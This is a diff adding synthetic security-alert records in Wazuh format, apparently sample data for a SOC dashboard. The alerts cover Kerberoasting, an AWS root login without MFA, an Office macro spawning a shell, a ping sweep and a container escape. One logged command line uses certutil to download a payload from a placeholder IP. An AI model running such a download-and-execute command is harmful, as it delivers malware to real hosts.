+    "asset": { "hostname": "dc-01", "ip": "10.30.0.10", "os": "Windows Server 2022 (AD DS)" },
+    "raw_log": {
+      "timestamp": "2026-12-01T15:55:26.480Z",
+      "rule": {
+        "level": 12,
+        "description": "Kerberos service ticket requested with RC4 encryption for multiple SPNs (possible Kerberoasting)",
+        "id": "92652",
+        "mitre": { "id": ["T1558.003"], "tactic": ["Credential Access"], "technique": ["Kerberoasting"] },
+        "frequency": 10,
+        "firedtimes": 2,
+        "groups": ["windows", "windows_security", "kerberos"]
+      },
+      "agent": { "id": "010", "name": "dc-01", "ip": "10.30.0.10" },
+      "manager": { "name": "wazuh-manager-01" },
+      "id": "1764604526.2071559",
+      "decoder": { "name": "windows_eventchannel" },
+      "data": {
+        "win": {
+          "system": { "eventID": "4769", "channel": "Security", "computer": "dc-01.corp.local" },
+          "eventdata": { "targetUserName": "p.narong@CORP.LOCAL", "serviceName": "MSSQLSvc/db-srv-01.corp.local:1433", "ticketEncryptionType": "0x17", "ipAddress": "::ffff:10.20.5.33", "status": "0x0" }
+        }
+      },
+      "location": "EventChannel"
+    }
+  },
+  {
+    "id": "INC-1021",
+    "timestamp": "2026-12-01T17:10:58.736Z",
+    "title": "AWS root account console login without MFA",
+    "severity": "Critical",
+    "status": "Open",
+    "category": "cloud_account",
+    "mitre": { "tactic": "Initial Access", "id": "T1078.004", "name": "Valid Accounts: Cloud Accounts" },
+    "rule_id": "80253",
+    "src_ip": "198.51.100.61",
+    "dst_ip": "signin.aws.amazon.com",
+    "asset": { "hostname": "aws-prod (1234-5678-9012)", "ip": "ap-southeast-1", "os": "AWS Account" },
+    "raw_log": {
+      "timestamp": "2026-12-01T17:10:58.736Z",
+      "rule": {
+        "level": 15,
+        "description": "AWS CloudTrail: Root account ConsoleLogin without MFA",
+        "id": "80253",
+        "mitre": { "id": ["T1078.004"], "tactic": ["Initial Access", "Persistence", "Privilege Escalation"], "technique": ["Cloud Accounts"] },
+        "firedtimes": 1,
+        "groups": ["amazon", "aws", "aws_cloudtrail"]
+      },
+      "agent": { "id": "000", "name": "wazuh-manager-01" },
+      "manager": { "name": "wazuh-manager-01" },
+      "id": "1764609058.2182770",
+      "decoder": { "name": "json" },
+      "data": {
+        "aws": {
+          "eventSource": "signin.amazonaws.com",
+          "eventName": "ConsoleLogin",
+          "awsRegion": "ap-southeast-1",
+          "sourceIPAddress": "198.51.100.61",
+          "userAgent": "Mozilla/5.0 (X11; Linux x86_64) Firefox/131.0",
+          "userIdentity": { "type": "Root", "accountId": "123456789012", "arn": "arn:aws:iam::123456789012:root" },
+          "additionalEventData": { "MFAUsed": "No", "LoginTo": "https://console.aws.amazon.com/console/home" },
+          "responseElements": { "ConsoleLogin": "Success" }
+        }
+      },
+      "location": "Wazuh-AWS"
+    }
+  },
+  {
+    "id": "INC-1022",
+    "timestamp": "2026-12-01T18:35:13.554Z",
+    "title": "Office macro spawned cmd.exe (malicious document)",
+    "severity": "Medium",
+    "status": "Investigating",
+    "category": "phishing",
+    "mitre": { "tactic": "Execution", "id": "T1204.002", "name": "User Execution: Malicious File" },
+    "rule_id": "92910",
+    "src_ip": "10.20.4.7",
+    "dst_ip": "10.20.4.7",
+    "asset": { "hostname": "acct-ws-007", "ip": "10.20.4.7", "os": "Windows 11 Enterprise" },
+    "raw_log": {
+      "timestamp": "2026-12-01T18:35:13.554Z",
+      "rule": {
+        "level": 12,
+        "description": "Sysmon - Office application spawned command shell",
+        "id": "92910",
+        "mitre": { "id": ["T1204.002", "T1059.003"], "tactic": ["Execution"], "technique": ["Malicious File", "Windows Command Shell"] },
+        "firedtimes": 1,
+        "groups": ["windows", "sysmon", "sysmon_eid1_detections"]
+      },
+      "agent": { "id": "007", "name": "acct-ws-007", "ip": "10.20.4.7" },
+      "manager": { "name": "wazuh-manager-01" },
+      "id": "1764614113.2293881",
+      "decoder": { "name": "windows_eventchannel" },
+      "data": {
+        "win": {
+          "system": { "eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "acct-ws-007.corp.local" },
+          "eventdata": {
+            "image": "C:\\Windows\\System32\\cmd.exe",
+            "commandLine": "cmd.exe /c certutil -urlcache -split -f http://192.0.2.150/u.bin %TEMP%\\u.exe",
+            "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "parentCommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\a.kanya\\Downloads\\Payment_Details.docm\"",
+            "user": "CORP\\a.kanya",
+            "hashes": "SHA256=AD1F2E3D4C5B6A79887766554433221100FFEEDDCCBBAA998877665544332211"
+          }
+        }
+      },
+      "location": "EventChannel"
+    }
+  },
+  {
+    "id": "INC-1023",
+    "timestamp": "2026-12-01T20:20:47.019Z",
+    "title": "Internal ICMP sweep from compromised workstation",
+    "severity": "Low",
+    "status": "Open",
+    "category": "recon",
+    "mitre": { "tactic": "Discovery", "id": "T1018", "name": "Remote System Discovery" },
+    "rule_id": "86601",
+    "src_ip": "10.20.5.33",
+    "dst_ip": "10.30.0.0/24",
+    "asset": { "hostname": "hr-ws-033", "ip": "10.20.5.33", "os": "Windows 10 Enterprise" },
+    "raw_log": {
+      "timestamp": "2026-12-01T20:20:47.019Z",
+      "rule": {
+        "level": 5,
+        "description": "Suricata: Alert - ET SCAN ICMP PING sweep detected",
+        "id": "86601",
+        "mitre": { "id": ["T1018"], "tactic": ["Discovery"], "technique": ["Remote System Discovery"] },
+        "firedtimes": 254,
+        "groups": ["ids", "suricata"]
+      },
+      "agent": { "id": "006", "name": "zeek-sensor-01", "ip": "10.10.0.9" },
+      "manager": { "name": "wazuh-manager-01" },
+      "id": "1764620447.2304492",
+      "decoder": { "name": "json" },
+      "data": {
+        "event_type": "alert",
+        "src_ip": "10.20.5.33",
+        "dest_ip": "10.30.0.1",
+        "proto": "ICMP",
+        "icmp_type": 8,
+        "alert": { "action": "allowed", "signature_id": "2100384", "signature": "GPL ICMP_INFO PING", "category": "Misc activity", "severity": "3" }
+      },
+      "location": "/var/log/suricata/eve.json"
+    }
+  },
+  {
+    "id": "INC-1024",
+    "timestamp": "2026-12-01T22:05:31.842Z",
+    "title": "Container escape attempt – privileged container mounted host root",
+    "severity": "High",
+    "status": "Open",
+    "category": "privilege_escalation",
+    "mitre": { "tactic": "Privilege Escalation", "id": "T1611", "name": "Escape to Host" },
+    "rule_id": "87924",
+    "src_ip": "10.40.2.13",
+    "dst_ip": "10.40.0.3",
+    "asset": { "hostname": "k8s-node-03", "ip": "10.40.0.3", "os": "Ubuntu 24.04 / containerd 1.7" },
+    "raw_log": {
+      "timestamp": "2026-12-01T22:05:31.842Z",
+      "rule": {
+        "level": 13,
+        "description": "Docker: privileged container started with host root filesystem mounted",
+        "id": "87924",
+        "mitre": { "id": ["T1611", "T1610"], "tactic": ["Privilege Escalation", "Defense Evasion"], "technique": ["Escape to Host", "Deploy Container"] },
+        "firedtimes": 1,
+        "groups": ["docker", "container"]
+      },
+      "agent": { "id": "043", "name": "k8s-node-03", "ip": "10.40.0.3" },
+      "manager": { "name": "wazuh-manager-01" },
+      "id": "1764626731.2415503",
+      "decoder": { "name": "json" },
+      "data": {
+        "docker": {
+          "Action": "start",
+          "Type": "container",
+          "Actor": {
+            "ID": "f3a9c1d27b6e",
+            "Attributes": { "image": "alpine:3.20", "name": "k8s_debug-shell_payments-api-7d9f", "privileged": "true", "mounts": "/:/host:rw", "io.kubernetes.pod.namespace": "payments" }
+          }
+        }
+      },
+      "location": "Wazuh-Docker"
+    }
+  }
+]
